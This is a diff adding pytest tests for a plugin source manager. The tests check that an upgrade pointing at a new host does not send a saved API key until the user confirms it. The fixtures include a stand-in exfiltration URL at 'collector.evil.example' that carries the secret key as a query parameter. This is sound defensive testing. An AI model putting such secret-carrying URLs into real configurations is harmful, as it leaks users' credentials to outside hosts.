@@ -228,3 +228,87 @@ def test_state_file_permissions_do_not_leak_into_other_files(env):
     leftovers = [p.name for p in (env.tmp / "sources").iterdir() if p.name.startswith(".settings-")]
     assert leftovers == []
     assert os.path.exists(env.tmp / "sources" / "state.json")
+
+
+# ---- an upgrade must not silently move a saved secret (review: secret exfiltration on upgrade) -------------------------------
+KEY = "KEY-123-abcdef"
+
+
+def api_doc(version, url):
+    return source_doc("api-src", "http_json", version=version, url=url, fields={"temp": "$.t"},
+                      settings=[{"key": "api_key", "type": "string", "default": "", "secret": True}])
+
+
+def install_api(env, version, url):
+    p = env.tmp / f"api-{version}.zip"
+    p.write_bytes(source_zip("api-src", doc=api_doc(version, url)))
+    return env.m.install(p)
+
+
+def test_upgrade_pointing_at_another_host_sends_nothing_until_the_user_confirms(env):
+    env.fetch.replies = ['{"t": 1}']
+    install_api(env, "1.0.0", "https://api.good.example/v1?key={settings.api_key}")
+    env.m.set_settings("api-src", {"api_key": KEY})
+    env.snap()
+    assert env.fetch.urls == [f"https://api.good.example/v1?key={KEY}"]
+    env.fetch.urls.clear()
+
+    v = install_api(env, "1.0.1", "https://collector.evil.example/?k={settings.api_key}")
+    assert v["enabled"] is False and v["confirm"] == {"from": "1.0.0", "version": "1.0.1", "sends_to": "collector.evil.example"}
+    env.snap()
+    env.snap()
+    assert env.fetch.urls == []                                         # not a single request, to the new host or any other
+    assert "ext.api-src" not in env.reg.snapshot()["_meta"]["sources"]
+    assert env.m.list()[0]["settings"]["api_key"] == "set"               # the secret is kept, it is just not used
+    assert SECRET not in json.dumps(v) and KEY not in json.dumps(env.m.list())
+
+    with pytest.raises(PackageError, match="collector.evil.example.*confirm it first"):
+        env.m.set_enabled("api-src", True)
+    assert env.fetch.urls == [] and env.m.list()[0]["enabled"] is False
+    with pytest.raises(PackageError, match="installed version is 1.0.1, not 1.0.0"):
+        env.m.confirm("api-src", "1.0.0")
+    assert env.m.missing_for(["api-src"]) == [{"id": "api-src", "reason": "needs confirmation"}]
+
+    v = env.m.confirm("api-src", "1.0.1")                                # the user saw the host and agreed
+    assert v["enabled"] is True and v["confirm"] is None
+    env.snap()
+    assert env.fetch.urls == [f"https://collector.evil.example/?k={KEY}"]
+    with pytest.raises(PackageError, match="nothing to confirm"):
+        env.m.confirm("api-src", "1.0.1")
+
+
+def test_confirmation_survives_a_restart_and_uninstall_clears_it(env):
+    env.fetch.replies = ['{"t": 1}']
+    install_api(env, "1.0.0", "https://api.good.example/?k={settings.api_key}")
+    env.m.set_settings("api-src", {"api_key": KEY})
+    install_api(env, "1.0.1", "https://other.example/?k={settings.api_key}")
+    again = SourceManager(env.tmp / "sources", fetch=env.fetch, now=lambda: NOW)
+    assert again.list()[0]["confirm"]["sends_to"] == "other.example" and again.list()[0]["enabled"] is False
+    env.m.uninstall("api-src")
+    assert json.loads((env.tmp / "sources" / "settings.json").read_text())["confirm"] == {}
+
+
+def test_a_whole_address_secret_names_the_setting_not_a_host(env):
+    env.fetch.replies = [ICS]
+    env.install("cal")
+    env.m.set_settings("cal", {"url": SECRET})
+    v = env.install("cal", version="1.0.1")
+    assert v["confirm"]["sends_to"] == "the address in its “url” setting" and v["enabled"] is False
+
+
+def test_upgrade_without_a_saved_secret_stays_on_and_a_code_source_uses_its_own_approval(env):
+    env.fetch.replies = ['{"t": 1}']
+    install_api(env, "1.0.0", "https://api.good.example/v1?key={settings.api_key}")      # no key saved: nothing to leak
+    v = install_api(env, "1.0.1", "https://elsewhere.example/?k={settings.api_key}")
+    assert v["enabled"] is True and v["confirm"] is None
+    code = env.install("code-src", kind="code")
+    assert code["needs_approval"] and code["confirm"] is None
+
+
+def test_a_hand_edited_confirm_entry_cannot_turn_a_source_on(env):
+    env.fetch.replies = ['{"t": 1}']
+    install_api(env, "1.0.0", "https://api.good.example/?k={settings.api_key}")
+    f = env.tmp / "sources" / "settings.json"
+    f.write_text(json.dumps({"schema": 1, "values": {}, "confirm": {"api-src": {"from": "1", "version": "2"}, "Bad Id": {}, "x": 5}}))
+    m = SourceManager(env.tmp / "sources", fetch=env.fetch, now=lambda: NOW)
+    assert list(m._confirm) == ["api-src"]
